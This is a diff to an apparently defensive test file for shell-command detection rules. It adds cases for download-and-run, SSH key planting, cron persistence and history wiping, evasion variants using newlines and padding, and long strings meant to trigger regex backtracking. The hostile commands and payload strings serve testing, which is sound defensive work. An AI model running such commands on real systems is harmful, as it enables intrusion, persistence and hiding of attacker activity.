@@ -54,6 +54,7 @@ FIRES = {
         run("sudo nproc"),
         run("echo x; cat /etc/os-release"),
         run("X=$(uname -m)"),
+        run("cd /tmp\nuname -a\nls"),
     ],
     DOWNLOAD: [
         run("wget http://192.0.2.10/a.sh"),
@@ -61,17 +62,24 @@ FIRES = {
         run("/bin/busybox tftp -g -r a 192.0.2.10"),
         run("WGET=1; /usr/bin/wget -q example.com/a"),
         run("x=`curl 192.0.2.10:8080/a`"),
+        run("#!/bin/sh\ncd /tmp\nwget http://192.0.2.10/a"),
+        run("cd /tmp\r\ncurl http://192.0.2.10/a"),
+        run("if true; then wget http://192.0.2.10/a; fi"),
+        run('sh -c "wget http://192.0.2.10/a"'),
+        run("#" + "x" * 50_000 + ";wget http://192.0.2.10/a"),
     ],
     KEYS: [
         run('echo "ssh-rsa AAAA x" >> ~/.ssh/authorized_keys'),
         run("cd ~ && mkdir -p .ssh && echo ssh-rsa>.ssh/authorized_keys"),
         run("echo k | tee -a /root/.ssh/authorized_keys"),
         run("mv /tmp/k /root/.ssh/authorized_keys"),
+        run("mv /tmp/k ~/.ssh/authorized_keys\nls"),
     ],
     CRON: [
         run('(crontab -l; echo "* * * * * /tmp/a") | crontab -'),
         run('echo "* * * * * root /tmp/a" > /etc/cron.d/x'),
         run("crontab /tmp/jobs"),
+        run("ls\ncrontab /tmp/jobs\nls"),
         run("echo x >> /var/spool/cron/crontabs/root"),
         run("cp /tmp/a /etc/cron.hourly/a"),
     ],
@@ -82,6 +90,7 @@ FIRES = {
     ],
     CLEARING: [
         run("history -c"),
+        run("ls\nhistory -c"),
         run("rm -rf ~/.bash_history"),
         run("cat /dev/null > /var/log/wtmp"),
         run("ln -sf /dev/null ~/.bash_history"),
@@ -117,6 +126,7 @@ QUIET = {
         run("tail /var/log/auth.log"),
         run("echo x >> /var/log/app.log"),
         run("rm /tmp/a"),
+        run("rm /tmp/a\ncat /var/log/syslog"),
         run("cat ~/.bash_history"),
     ],
 }
@@ -127,6 +137,16 @@ PRIORITY = [
     (KEYS, run("uname -a; echo k >> ~/.ssh/authorized_keys; history -c")),
     (DOWNLOAD, run("uname -a; wget http://192.0.2.10/a; rm ~/.bash_history")),
 ]
+
+# Long lines built to make a careless pattern backtrack for seconds. 18 KB is
+# enough to show it and fits the 64 KB limit of the logtest socket.
+SLOW = [
+    (unit * (18_000 // len(unit)))
+    for unit in (
+        "rm ", "cp ", "cat ", "ln ", "wget ", "wget a.", "sudo ", "> ", ">", "of=", "\n", "(;",
+        "tee ", "grep ", "1.1.1.", "/a", "crontab ", "sed -i ", "journalctl ", "; ", "\t",
+    )
+]  # fmt: skip
 
 # The commands only count as commands. Text an attacker puts elsewhere does not.
 NOT_COMMANDS = [
